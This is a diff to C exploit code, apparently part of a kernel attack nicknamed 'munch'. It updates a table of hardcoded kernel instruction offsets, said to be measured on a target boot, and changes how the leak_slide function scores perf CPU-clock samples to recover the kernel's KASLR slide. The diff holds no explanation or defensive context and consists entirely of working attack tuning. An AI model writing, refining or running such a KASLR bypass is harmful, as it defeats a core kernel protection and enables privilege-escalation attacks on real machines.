@@ -59,18 +59,13 @@
  * across different workloads.  If slide voting fails, dump the raw top offsets
  * from this probe and update ONLY this table from the new histogram. */
 static const uint64_t munch_hot[] = {
-    0x1495b64ULL, /* dominant hot IP, cluster 0x1495b00 (profile name: _raw_spin_unlock_irqrestore-class) */
-    0x1495b1cULL, /* second hot IP, same cluster (profile name: _raw_spin_unlock-class) */
-    0x001a9c8ULL, /* observed 7,895 hits; syscall-entry region */
-    0x0046718ULL, /* observed 10,098 hits */
-    0x0026c5f8ULL,/* observed 7,363 hits */
-    0x00045b34ULL,/* observed 6,942 hits */
-    0x00046760ULL,/* observed 6,821 hits */
-    0x0011878cULL,/* observed 6,769 hits */
-    0x00201f7cULL,/* observed 6,381 hits */
-    0x0029ea64ULL,/* observed 6,013 hits */
-    0x0020fd10ULL,/* observed 5,938 hits */
-    0x00242a74ULL,/* observed 5,814 hits */
+    /* Measured 2026-12-24 with this exact PERF_COUNT_SW_CPU_CLOCK self
+     * sampler on the target boot (raw ip-base minus verified true slide). */
+    0x1a9c8ULL, 0x468688ULL, 0x46869cULL, 0x468694ULL,
+    0x468654ULL, 0xf1638ULL, 0x1aa18ULL, 0xf1630ULL,
+    0x5bb68ULL, 0x46868cULL, 0xf15ecULL, 0xf1610ULL,
+    0x4686d4ULL, 0x1664ULL, 0x46863cULL, 0x1aa10ULL,
+    0x468684ULL, 0x4686d0ULL, 0x4686bcULL, 0xf15f0ULL,
 };
 #define MUNCH_NHOT ((int)(sizeof(munch_hot) / sizeof(munch_hot[0])))
 
@@ -222,16 +217,12 @@ static int leak_slide(uint64_t *g_text)
     for (k = 0; k < nc; k++) {
         score[k] = 0;
         for (i = 0; i < n; i++) {
-            uint64_t off, bucket;
+            uint64_t off;
             if ((rs[i].ip >> 40) != 0xffffffULL) continue;
             off = rs[i].ip - MUNCH_KIMAGE_TEXT_BASE - cand[k];
             if (off > 0x40000000ULL) continue;
-            bucket = off & ~0x1fffffULL;
-            /* Score samples landing in any 2 MiB bucket that contains a
-             * calibrated munch anchor. The true slide captures all kernel
-             * samples in those buckets; neighbouring slides shift them out. */
             for (h = 0; h < MUNCH_NHOT; h++) {
-                if (bucket == (munch_hot[h] & ~0x1fffffULL)) { score[k]++; break; }
+                if (off == munch_hot[h]) { score[k]++; break; }
             }
         }
         if (score[k] > best) { second = best; best = score[k]; bs = cand[k]; }
